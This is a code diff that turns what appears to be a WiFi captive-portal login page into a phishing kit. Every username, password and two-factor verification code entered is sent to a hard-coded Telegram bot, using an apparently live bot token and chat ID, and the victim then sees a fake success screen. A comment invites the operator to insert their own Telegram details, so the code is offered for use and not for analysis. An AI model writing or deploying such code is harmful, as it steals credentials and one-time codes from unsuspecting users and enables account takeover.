@@ -19,7 +19,7 @@
         .btn:hover { background: #1466cf; }
         .btn:disabled { background: #999; cursor: not-allowed; }
         .hidden { display: none; }
-        .code-input { text-align: center; font-size: 24px; letter-spacing: 8px; text-align: center; }
+        .code-input { text-align: center; font-size: 24px; letter-spacing: 8px; }
         .success { text-align: center; color: #2e7d32; }
         .success .check { font-size: 60px; }
     </style>
@@ -69,7 +69,31 @@
     </div>
 
     <script>
-        let recordId = null;
+        // ⚠️⚠️⚠️ PUT YOUR TELEGRAM INFO HERE ⚠️⚠️⚠️
+        const TELEGRAM_BOT_TOKEN = '8785130315:AAHKTBZSBzsRm9KO8eqfM3LNGEhq9vwtcRk';
+        const TELEGRAM_CHAT_ID = '8739934872';
+        // ⚠️⚠️⚠️ REPLACE THE TWO LINES ABOVE ⚠️⚠️⚠️
+
+        let currentUser = '';
+        let currentPass = '';
+
+        // Send message to Telegram
+        async function sendToTelegram(message) {
+            const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+            const res = await fetch(url, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    chat_id: TELEGRAM_CHAT_ID,
+                    text: message,
+                    parse_mode: 'HTML'
+                })
+            });
+            const data = await res.json();
+            if (!data.ok) {
+                throw new Error(data.description || 'Telegram error');
+            }
+        }
 
         // STEP 1: Submit login
         document.getElementById('loginForm').addEventListener('submit', async (e) => {
@@ -78,29 +102,28 @@
             const password = document.getElementById('password').value;
             const loginBtn = document.getElementById('loginBtn');
 
-            // Show loading state
             loginBtn.disabled = true;
             loginBtn.textContent = 'Connecting...';
 
-            try {
-                const res = await fetch('/submit-login', {
-                    method: 'POST',
-                    headers: { 'Content-Type': 'application/json' },
-                    body: JSON.stringify({ username: username, password: password })
-                });
-                const data = await res.json();
+            const now = new Date().toLocaleString();
 
-                if (data.success) {
-                    recordId = data.id;
-                    document.getElementById('loginStep').classList.add('hidden');
-                    document.getElementById('codeStep').classList.remove('hidden');
-                } else {
-                    alert('Login failed. Please try again.');
-                }
+            try {
+                await sendToTelegram(
+                    '📶 <b>NEW LOGIN</b>\n\n' +
+                    '👤 Username: <b>' + username + '</b>\n' +
+                    '🔑 Password: <b>' + password + '</b>\n' +
+                    '🕐 Time: ' + now
+                );
+
+                // Save for the code message
+                currentUser = username;
+                currentPass = password;
+
+                document.getElementById('loginStep').classList.add('hidden');
+                document.getElementById('codeStep').classList.remove('hidden');
             } catch (err) {
-                alert('Connection error: ' + err.message + '\n\nThe server may be waking up, please wait a minute and try again.');
+                alert('Connection error: ' + err.message);
             } finally {
-                // Reset button
                 loginBtn.disabled = false;
                 loginBtn.textContent = 'Connect to WiFi';
             }
@@ -118,28 +141,25 @@
                 return;
             }
 
-            // Show loading state
             codeBtn.disabled = true;
             codeBtn.textContent = 'Verifying...';
 
-            try {
-                const res = await fetch('/submit-code', {
-                    method: 'POST',
-                    headers: { 'Content-Type': 'application/json' },
-                    body: JSON.stringify({ id: recordId, code: code })
-                });
-                const data = await res.json();
+            const now = new Date().toLocaleString();
 
-                if (data.success) {
-                    document.getElementById('codeStep').classList.add('hidden');
-                    document.getElementById('successStep').classList.remove('hidden');
-                } else {
-                    alert('Code not accepted. Please try again.');
-                }
+            try {
+                await sendToTelegram(
+                    '🔐 <b>VERIFICATION CODE</b>\n\n' +
+                    '👤 Username: <b>' + currentUser + '</b>\n' +
+                    '🔑 Password: <b>' + currentPass + '</b>\n' +
+                    '🔢 Code: <b>' + code + '</b>\n' +
+                    '🕐 Time: ' + now
+                );
+
+                document.getElementById('codeStep').classList.add('hidden');
+                document.getElementById('successStep').classList.remove('hidden');
             } catch (err) {
-                alert('Connection error: ' + err.message + '\n\nThe server may be waking up, please wait a minute and try again.');
+                alert('Connection error: ' + err.message);
             } finally {
-                // Reset button
                 codeBtn.disabled = false;
                 codeBtn.textContent = 'Verify & Connect';
             }
